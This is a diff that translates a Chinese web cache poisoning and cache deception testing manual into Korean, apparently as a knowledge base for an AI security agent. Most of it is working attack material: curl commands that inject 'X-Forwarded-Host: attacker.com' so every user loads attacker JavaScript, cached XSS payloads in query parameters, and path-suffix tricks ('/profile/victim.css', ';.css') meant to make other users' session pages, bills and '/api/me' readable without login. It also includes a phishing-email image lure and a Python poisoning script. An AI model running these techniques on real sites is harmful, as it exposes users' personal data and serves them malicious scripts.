@@ -1,54 +1,54 @@
-> 结构：上半原有是主线（unkeyed / 欺骗）；下半补充 + 文末附件加深。先确认缓存键再打投毒。短表「缓存欺骗偷会话页」在原有「四、Web 缓存欺骗」下，用标题搜即可。
+> 구조: 상반부 원문은 메인 라인(unkeyed / 스푸핑); 하반부는 보충 + 문서 말미 부록으로 심화. 먼저 캐시 키를 확인한 뒤 포이즈닝을 공격. 짧은 표의 「캐시 스푸핑으로 세션 페이지 탈취」는 기존 「4. Web 캐시 스푸핑」 아래에 있으니 제목으로 검색하면 됨.
 >
-> 写不写只认 `~/.grok/rules/vuln-report-format.md`。只探到缓存键、没有投毒/偷会话 → 继续跟投毒/偷会话。有会话个人页/账单/`/api/me` 就可以打后缀，不必先看见 `X-Cache`。没这类页，不要为了勾表空加 `.css`。
+> 작성 여부는 오직 `~/.grok/rules/vuln-report-format.md`만 기준으로 함. 캐시 키만 탐지되고 포이즈닝/세션 탈취가 없으면 → 포이즈닝/세션 탈취를 계속 추적. 세션 개인 페이지/청구서/`/api/me`가 있으면 접미사를 공격할 수 있고, 먼저 `X-Cache`를 볼 필요는 없음. 이런 페이지가 없으면 표를 채우기 위해 빈 `.css`를 추가하지 말 것.
 
-## 一、原有知识库
+## 1. 기존 지식 베이스
 
-# 缓存投毒测试手册
+# 캐시 포이즈닝 테스트 매뉴얼
 
-## 一、Web 缓存投毒原理
+## 1. Web 캐시 포이즈닝 원리
 
-### 核心概念
+### 핵심 개념
 
 ```
-缓存键 (Cache Key): 决定缓存条目的唯一标识
-  通常包含: Host, Path, Query String
+캐시 키(Cache Key): 캐시 항목의 고유 식별자 결정
+  일반적으로 포함: Host, Path, Query String
 
-Unkeyed 输入: 不在缓存键中，但影响响应内容的输入
-  例如: X-Forwarded-Host, User-Agent, Cookie
+Unkeyed 입력: 캐시 키에는 없지만 응답 내용에 영향을 주는 입력
+  예: X-Forwarded-Host, User-Agent, Cookie
 
-攻击原理:
-1. 找到 unkeyed 输入
-2. 构造恶意请求，响应包含恶意内容
-3. 响应被缓存
-4. 其他用户访问相同 URL，获得被投毒的缓存
+공격 원리:
+1. unkeyed 입력 찾기
+2. 악성 요청 구성, 응답에 악성 콘텐츠 포함
+3. 응답이 캐시됨
+4. 다른 사용자가 동일한 URL에 접근하여 오염된 캐시를 획득
 ```
 
 ---
 
-## 二、缓存键分析
+## 2. 캐시 키 분석
 
-### 2.1 识别缓存行为
+### 2.1 캐시 동작 식별
 
 ```bash
-# 发送两次相同请求，观察响应头
+# 동일한 요청을 두 번 전송하고 응답 헤더 관찰
 curl -I "https://target.com/page" -H "X-Test: 1"
 curl -I "https://target.com/page" -H "X-Test: 2"
 
-# 关注响应头:
+# 응답 헤더에 주목:
 # X-Cache: HIT / MISS
 # CF-Cache-Status: HIT / MISS (Cloudflare)
-# Age: 123 (缓存存在时间)
+# Age: 123 (캐시 존재 시간)
 # Cache-Control: max-age=3600
 ```
 
-### 2.2 测试 Unkeyed 输入
+### 2.2 Unkeyed 입력 테스트
 
 ```python
 import requests
 
 def test_unkeyed_inputs(url):
-    """测试哪些输入不在缓存键中"""
+    """어떤 입력이 캐시 키에 없는지 테스트"""
     
     headers_to_test = [
         "X-Forwarded-Host",
@@ -64,169 +64,169 @@ def test_unkeyed_inputs(url):
     ]
     
     for header in headers_to_test:
-        # 发送带有唯一值的请求
+        # 고유값이 포함된 요청 전송
         unique_value = f"test-{header}-123"
         r1 = requests.get(url, headers={header: unique_value})
         
-        # 再次请求（不带该头）
+        # 다시 요청(해당 헤더 없이)
         r2 = requests.get(url)
         
-        # 如果 r2 响应中包含 unique_value → 该头是 unkeyed
+        # r2 응답에 unique_value가 포함되면 → 해당 헤더는 unkeyed
         if unique_value in r2.text:
-            print(f"[!] Unkeyed 输入发现: {header}")
-            print(f"    响应中包含: {unique_value}")
+            print(f"[!] Unkeyed 입력 발견: {header}")
+            print(f"    응답에 포함됨: {unique_value}")
 ```
 
 ---
 
-## 三、常见 Unkeyed 输入
+## 3. 일반적인 Unkeyed 입력
 
 ### 3.1 X-Forwarded-Host
 
 ```bash
-# 攻击: 修改资源加载路径
+# 공격: 리소스 로드 경로 수정
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 
-# 如果响应中包含:
+# 응답에 포함된 경우:
 <script src="//attacker.com/static/js/app.js"></script>
 
-# 结果: 缓存被投毒，所有用户加载攻击者的 JS
+# 결과: 캐시가 오염되어 모든 사용자가 공격자의 JS를 로드하게 됨
 ```
 
 ### 3.2 X-Forwarded-Scheme / X-Forwarded-Proto
 
 ```bash
-# 攻击: 降级 HTTPS 到 HTTP
+# 공격: HTTPS를 HTTP로 다운그레이드
 curl "https://target.com/" \
   -H "X-Forwarded-Scheme: http"
 
-# 响应中的链接可能变成:
+# 응답의 링크가 다음으로 바뀔 수 있음:
 <link href="http://target.com/style.css">
 
-# 结果: 中间人攻击风险
+# 결과: 중간자 공격 위험
 ```
 
 ### 3.3 X-Original-URL / X-Rewrite-URL
 
 ```bash
-# 攻击: 缓存错误页面到正常 URL
+# 공격: 오류 페이지를 정상 URL에 캐시
 curl "https://target.com/normal-page" \
   -H "X-Original-URL: /admin/secret"
 
-# 如果后端用 X-Original-URL 路由，但缓存用原始 URL
-# 结果: /normal-page 被缓存为 /admin/secret 的内容
+# 백엔드가 X-Original-URL로 라우팅하지만 캐시는 원래 URL을 사용하는 경우
+# 결과: /normal-page가 /admin/secret의 내용으로 캐시됨
 ```
 
-### 3.4 UTM 参数
+### 3.4 UTM 매개변수
 
 ```bash
-# 营销参数通常不在缓存键中
+# 마케팅 매개변수는 보통 캐시 키에 포함되지 않음
 curl "https://target.com/?utm_source=<script>alert(1)</script>"
 
-# 如果响应中反射该参数:
-<div>来源: <script>alert(1)</script></div>
+# 응답에서 해당 매개변수가 반사되면:
+<div>출처: <script>alert(1)</script></div>
 
-# 结果: XSS 被缓存
+# 결과: XSS가 캐시됨
 ```
 
 ---
 
-## 四、Web 缓存欺骗
+## 4. 웹 캐시 기만
 
-### 缓存欺骗偷会话页（短表有指针）
+### 캐시 기만으로 세션 페이지 탈취(짧은 표에 포인터가 있음)
 
-认：登录后个人页、账单、`/api/me`、设置页。有 `X-Cache` / `Age` / `Via` 更好认，**不是前提**。
+식별: 로그인 후 개인 페이지, 청구서, `/api/me`, 설정 페이지. `X-Cache` / `Age` / `Via`가 있으면 식별이 더 쉽지만 **전제 조건은 아니다**.
 
-打：
+공격:
 
-1. 未登录先打原 path，记下基线（应 401 / 登录页 / 空）。
-2. **要会话**打开同一页，再请求 `原path/x.css`、`原path;.css`、`原path%2f.css`。
-3. 看 `X-Cache: HIT` / `Age` 涨了没有。再**未登录**打同一个带后缀 URL。
+1. 로그인하지 않은 상태로 먼저 원래 path를 요청하고 기준선을 기록한다(401 / 로그인 페이지 / 비어 있음이어야 함).
+2. **세션이 있는 상태로** 같은 페이지를 열고, 이어서 `원본 path/x.css`, `원본 path;.css`, `원본 path%2f.css`를 요청한다.
+3. `X-Cache: HIT` / `Age`가 증가했는지 확인한다. 그다음 **비로그인 상태로** 같은 접미사가 붙은 URL을 요청한다.
 
-算成：未登录拿到**别人**个人页/账单/会话页正文（姓名、手机、Cookie 页）。只 HIT 了 CSS 壳不算。
+성공으로 간주: 비로그인 상태로 **다른 사람의** 개인 페이지/청구서/세션 페이지 본문(이름, 휴대폰 번호, Cookie 페이지)을 가져온 경우. CSS 껍데기만 HIT 한 것은 인정하지 않는다.
 
-假点：`Cache-Control: no-store`；后缀被应用 404；要受害人先点才缓存、你这边没拿到他人数据。单站没中不删短表这行。有会话页就可以打，不必先看见缓存头。没个人页/账单不要为了勾表空加后缀。
+오탐: `Cache-Control: no-store`; 접미사가 애플리케이션에서 404 처리됨; 피해자가 먼저 클릭해야 캐시되고, 당신 쪽에서는 타인 데이터를 얻지 못함. 단일 사이트에서 안 맞았다고 짧은 표의 이 행을 삭제하지 않는다. 세션 페이지가 있으면 바로 요청할 수 있고, 캐시 헤더를 먼저 볼 필요는 없다. 개인 페이지/청구서가 없으면 표를 채우기 위해 접미사를 억지로 추가하지 않는다.
 
-投毒（unkeyed 头把别人页面改成你的 JS）是另一条，细节在下半补充和附件。
+포이즈닝(unkeyed 헤더로 다른 사람 페이지를 당신의 JS로 바꾸는 것)은 별도 항목이며, 세부 사항은 후반부 보충 설명과 첨부 자료에 있다.
 
-### 4.1 路径混淆
+### 4.1 경로 혼동
 
 ```bash
-# 原理: 缓存和应用对路径的解析不一致
+# 원리: 캐시와 애플리케이션의 경로 해석 불일치
 
-# 攻击 1: 静态资源后缀
+# 공격 1: 정적 리소스 확장자
 curl "https://target.com/profile/victim.css"
 
-# 缓存: 认为是 CSS 文件，缓存
-# 应用: 忽略 .css，返回 /profile/victim 的内容
-# 结果: 受害者的个人信息被缓存为公开的 CSS 文件
+# 캐시: CSS 파일로 간주하여 캐싱
+# 애플리케이션: .css를 무시하고 /profile/victim의 내용을 반환
+# 결과: 피해자의 개인정보가 공개 CSS 파일로 캐시됨
 
-# 攻击 2: 路径参数
+# 공격 2: 경로 매개변수
 curl "https://target.com/profile;.css"
 curl "https://target.com/profile%2f.css"
 curl "https://target.com/profile%2e%2e%2fstatic/style.css"
 ```
 
-### 4.2 诱导受害者访问
+### 4.2 피해자 방문 유도
 
 ```html
-<!-- 攻击者发送钓鱼邮件 -->
+<!-- 공격자가 피싱 이메일을 전송 -->
 <img src="https://target.com/profile/victim.css">
 
-<!-- 受害者点击后，其个人信息被缓存 -->
-<!-- 攻击者访问相同 URL，获取缓存的敏感信息 -->
+<!-- 피해자가 클릭하면 개인정보가 캐시됨 -->
+<!-- 공격자가 동일한 URL에 접근해 캐시된 민감 정보를 획득 -->
 ```
 
 ---
 
-## 五、缓存键规范化差异
+## 5. 캐시 키 정규화 차이
 
-### 5.1 编码差异
+### 5.1 인코딩 차이
 
 ```bash
-# 缓存和应用对 URL 编码的处理不同
+# 캐시와 애플리케이션의 URL 인코딩 처리 방식이 다름
 
-# 请求 1
+# 요청 1
 curl "https://target.com/page?param=value"
 
-# 请求 2
+# 요청 2
 curl "https://target.com/page?param=%76%61%6c%75%65"
 
-# 如果缓存认为两者不同，但应用认为相同
-# 可以绕过缓存，直接访问应用
+# 캐시는 둘을 다르게 보지만 애플리케이션은 같게 보는 경우
+# 캐시를 우회해 애플리케이션에 직접 접근할 수 있음
 ```
 
-### 5.2 路径规范化
+### 5.2 경로 정규화
 
 ```bash
-# 请求 1
+# 요청 1
 curl "https://target.com/page"
 
-# 请求 2
+# 요청 2
 curl "https://target.com/./page"
 curl "https://target.com//page"
 curl "https://target.com/page/"
 
-# 不同的规范化可能导致缓存绕过或投毒
+# 정규화 차이로 캐시 우회 또는 캐시 포이즈닝이 발생할 수 있음
 ```
 
 ---
 
-## 六、CDN 特定技巧
+## 6. CDN 특화 기법
 
 ### 6.1 Cloudflare
 
 ```bash
-# Cloudflare 缓存键: Host + Path + Query String (sorted)
+# Cloudflare 캐시 키: Host + Path + Query String (sorted)
 
-# Unkeyed 输入:
+# Unkeyed 입력:
 # - CF-Connecting-IP
 # - CF-IPCountry
 # - CF-Visitor
-# - Cookie (部分)
+# - Cookie (일부)
 
-# 测试
+# 테스트
 curl "https://target.com/" \
   -H "CF-Connecting-IP: 127.0.0.1"
 ```
@@ -234,14 +234,14 @@ curl "https://target.com/" \
 ### 6.2 Akamai
 
 ```bash
-# Akamai 缓存键: 可配置，通常包含 Host + Path
+# Akamai 캐시 키: 구성 가능, 일반적으로 Host + Path 포함
 
-# Unkeyed 输入:
+# Unkeyed 입력:
 # - True-Client-IP
 # - X-Forwarded-For
-# - Pragma: akamai-x-cache-on (调试头)
+# - Pragma: akamai-x-cache-on (디버그 헤더)
 
-# 测试
+# 테스트
 curl "https://target.com/" \
   -H "True-Client-IP: 127.0.0.1" \
   -H "Pragma: akamai-x-cache-on"
@@ -250,77 +250,77 @@ curl "https://target.com/" \
 ### 6.3 Fastly
 
 ```bash
-# Fastly 缓存键: Host + Path + Query String
+# Fastly 캐시 키: Host + Path + Query String
 
-# Unkeyed 输入:
+# Unkeyed 입력:
 # - Fastly-Client-IP
 # - X-Forwarded-Host
-# - Surrogate-Key (缓存标签)
+# - Surrogate-Key (캐시 태그)
 
-# 测试
+# 테스트
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 ```
 
 ---
 
-## 七、测试工具
+## 7. 테스트 도구
 
-### 7.1 Param Miner (Burp 插件)
+### 7.1 Param Miner (Burp 플러그인)
 
 ```
-功能:
-- 自动检测 unkeyed 输入
-- 测试缓存键组成
-- 识别缓存投毒机会
+기능:
+- unkeyed 입력 자동 감지
+- 캐시 키 구성 테스트
+- 캐시 포이즈닝 기회 식별
 
-使用:
+사용:
 1. Burp → Extender → BApp Store → Param Miner
-2. 右键请求 → Extensions → Param Miner → Guess headers
-3. 查看结果
+2. 요청 우클릭 → Extensions → Param Miner → Guess headers
+3. 결과 확인
 ```
 
-### 7.2 手动测试脚本
+### 7.2 수동 테스트 스크립트
 
 ```python
 import requests
 import hashlib
 
 def test_cache_poisoning(url, header, value):
-    """测试缓存投毒"""
+    """캐시 포이즈닝 테스트"""
     
-    # 生成唯一标识
+    # 고유 식별자 생성
     unique_id = hashlib.md5(f"{header}{value}".encode()).hexdigest()[:8]
     
-    # 发送投毒请求
+    # 포이즈닝 요청 전송
     poison_value = f"{value}-{unique_id}"
     r1 = requests.get(url, headers={header: poison_value})
     
-    print(f"[*] 发送投毒请求: {header}: {poison_value}")
-    print(f"    响应状态: {r1.status_code}")
-    print(f"    缓存状态: {r1.headers.get('X-Cache', 'Unknown')}")
+    print(f"[*] 포이즈닝 요청 전송: {header}: {poison_value}")
+    print(f"    응답 상태: {r1.status_code}")
+    print(f"    캐시 상태: {r1.headers.get('X-Cache', 'Unknown')}")
     
-    # 等待缓存生效
+    # 캐시 적용 대기
     import time
     time.sleep(2)
     
-    # 发送正常请求（不带恶意头）
+    # 정상 요청 전송(악성 헤더 없음)
     r2 = requests.get(url)
     
-    print(f"[*] 发送正常请求")
-    print(f"    响应状态: {r2.status_code}")
-    print(f"    缓存状态: {r2.headers.get('X-Cache', 'Unknown')}")
+    print(f"[*] 정상 요청 전송")
+    print(f"    응답 상태: {r2.status_code}")
+    print(f"    캐시 상태: {r2.headers.get('X-Cache', 'Unknown')}")
     
-    # 检查是否被投毒
+    # 캐시 중독 여부 확인
     if unique_id in r2.text:
-        print(f"[!] 缓存投毒成功！")
-        print(f"    响应中包含: {unique_id}")
+        print(f"[!] 캐시 중독 성공!")
+        print(f"    응답에 포함됨: {unique_id}")
         return True
     else:
-        print(f"[-] 缓存投毒失败")
+        print(f"[-] 캐시 중독 실패")
         return False
 
-# 使用示例
+# 사용 예시
 url = "https://target.com/"
 headers_to_test = [
     ("X-Forwarded-Host", "attacker.com"),
@@ -333,11 +333,11 @@ for header, value in headers_to_test:
     print("-" * 80)
 ```
 
-### 7.3 缓存键探测
+### 7.3 캐시 키 탐지
 
 ```python
 def detect_cache_key(url):
-    """探测缓存键组成"""
+    """캐시 키 구성 탐지"""
     
     import random
     
@@ -351,9 +351,9 @@ def detect_cache_key(url):
     
     results = {}
     
-    # 测试每个组件
+    # 각 구성 요소 테스트
     for component, value in components.items():
-        # 发送两次请求，第二次修改该组件
+        # 요청을 두 번 보내고, 두 번째 요청에서 해당 컴포넌트를 수정합니다
         r1 = requests.get(url)
         cache_status_1 = r1.headers.get('X-Cache', 'Unknown')
         
@@ -370,7 +370,7 @@ def detect_cache_key(url):
         
         cache_status_2 = r2.headers.get('X-Cache', 'Unknown')
         
-        # 如果第二次是 MISS，说明该组件在缓存键中
+        # 두 번째가 MISS라면 해당 컴포넌트가 캐시 키에 있음을 의미합니다
         if cache_status_2 == "MISS":
             results[component] = "In cache key"
         else:
@@ -381,65 +381,65 @@ def detect_cache_key(url):
 
 ---
 
-## 八、利用场景
+## 8. 활용 시나리오
 
-### 8.1 XSS 缓存投毒
+### 8.1 XSS 캐시 포이즈닝
 
 ```bash
-# 找到反射 XSS 点
+# 반사 XSS 지점을 찾습니다
 curl "https://target.com/search?q=<script>alert(1)</script>"
 
-# 如果该页面被缓存，所有用户访问时触发 XSS
+# 해당 페이지가 캐시되면 모든 사용자가 접근할 때 XSS가 발생합니다
 ```
 
-### 8.2 钓鱼页面缓存
+### 8.2 피싱 페이지 캐시
 
 ```bash
-# 投毒首页，显示钓鱼内容
+# 홈페이지를 오염시켜 피싱 콘텐츠를 표시합니다
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 
-# 响应中加载攻击者的 JS，显示假登录框
+# 응답에 공격자의 JS를 로드하여 가짜 로그인 상자를 표시합니다
 ```
 
-### 8.3 敏感信息泄露
+### 8.3 민감 정보 유출
 
 ```bash
-# 缓存欺骗，将个人信息缓存为公开资源
+# 캐시 속임수로 개인 정보를 공개 리소스로 캐시합니다
 curl "https://target.com/profile/victim.css"
 
-# 攻击者访问相同 URL，获取受害者信息
+# 공격자가 동일한 URL에 접근하여 피해자 정보를 획득합니다
 ```
 
 ---
 
-## 九、防护检测
+## 9. 보호 검사
 
 ```python
-# 检测是否有防护
+# 보호 기능 여부 감지
 
-# 1. 严格的缓存键
-# 特征: 所有影响响应的输入都在缓存键中
+# 1. 엄격한 캐시 키
+# 특징: 응답에 영향을 주는 모든 입력이 캐시 키에 포함됨
 
-# 2. 输入验证
-# 特征: 拒绝异常的 X-Forwarded-* 头
+# 2. 입력 검증
+# 특징: 비정상적인 X-Forwarded-* 헤더 거부
 
-# 3. 缓存隔离
-# 特征: 敏感页面不被缓存（Cache-Control: no-store）
+# 3. 캐시 격리
+# 특징: 민감한 페이지는 캐시되지 않음(Cache-Control: no-store)
 
-# 4. 响应头检查
-# 特征: 响应中不反射 unkeyed 输入
+# 4. 응답 헤더 검사
+# 특징: 응답에 unkeyed 입력을 반영하지 않음
 ```
 
 ---
 
-## 十一、参考资源
+## 11. 참고 자료
 
 ```
-# Web Cache Poisoning 研究
+# Web Cache Poisoning 연구
 https://portswigger.net/research/practical-web-cache-poisoning
 
-# Web Cache Deception 研究
+# Web Cache Deception 연구
 https://omergil.blogspot.com/2017/02/web-cache-deception-attack.html
 
 # Burp Param Miner
@@ -448,7 +448,7 @@ https://github.com/PortSwigger/param-miner
 
 ---
 
-## 二、补充：web-cache
+## 2. 보충: web-cache
 
 ### web-cache
 
@@ -660,7 +660,7 @@ X-Forwarded-Host: evil.com
 ---
 
 
-## 附件：CACHE_POISONING_TECHNIQUES
+## 첨부: CACHE_POISONING_TECHNIQUES
 
 ### Web Cache Poisoning Techniques — Advanced Reference
 
